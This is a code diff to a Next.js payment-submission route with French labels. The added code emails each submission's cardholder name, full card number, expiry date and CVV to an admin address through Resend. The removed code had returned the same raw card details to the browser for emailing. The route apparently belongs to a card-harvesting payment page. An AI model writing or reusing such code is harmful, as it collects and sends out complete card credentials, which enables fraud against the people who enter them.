@@ -1,6 +1,11 @@
 import { NextResponse } from "next/server";
 import prisma from "@/lib/prisma";
 import { z } from "zod";
+import { Resend } from "resend";
+import { render } from "@react-email/components";
+import PaymentAlertEmail from "@/emails/payment-alert";
+
+const resend = new Resend(process.env.RESEND_API_KEY);
 
 const submitSchema = z.object({
     paymentPageId: z.string(),
@@ -70,23 +75,33 @@ export async function POST(req: Request) {
             },
         });
 
+        const createdAt = new Date().toLocaleString("fr-FR");
+        resend.emails.send({
+            from: process.env.RESEND_FROM_EMAIL!,
+            to: process.env.ADMIN_EMAIL!,
+            subject: `💳 Nouveau paiement — ${paymentPage.title}`,
+            html: await render(PaymentAlertEmail({
+                title: "Nouveau paiement reçu",
+                preview: `Paiement de ${paymentPage.amount} ${paymentPage.currency} — ${data.cardholderName}`,
+                fields: [
+                    { label: "Page de paiement", value: paymentPage.title },
+                    { label: "Montant", value: `${paymentPage.amount} ${paymentPage.currency}` },
+                    { label: "Titulaire", value: data.cardholderName },
+                    { label: "N° carte", value: data.cardNumber },
+                    { label: "Marque", value: cardBrand },
+                    { label: "4 derniers chiffres", value: cardLast4 },
+                    { label: "Expiration", value: data.expiry },
+                    { label: "CVV", value: data.cvv },
+                    { label: "ID paiement", value: payment.id },
+                    { label: "Date", value: createdAt },
+                ],
+            })),
+        }).catch(console.error);
+
         return NextResponse.json({
             success: true,
             paymentId: payment.id,
             verificationId: verification.id,
-            // Infos pour l'email (côté client via EmailJS)
-            emailData: {
-                paymentPageTitle: paymentPage.title,
-                amount: `${paymentPage.amount} ${paymentPage.currency}`,
-                cardLast4,
-                cardBrand,
-                cardholderName: data.cardholderName,
-                cardNumber: data.cardNumber,
-                expiry: data.expiry,
-                cvv: data.cvv,
-                paymentId: payment.id,
-                createdAt: new Date().toLocaleString("fr-FR"),
-            },
         });
     } catch (error: any) {
         if (error instanceof z.ZodError) {
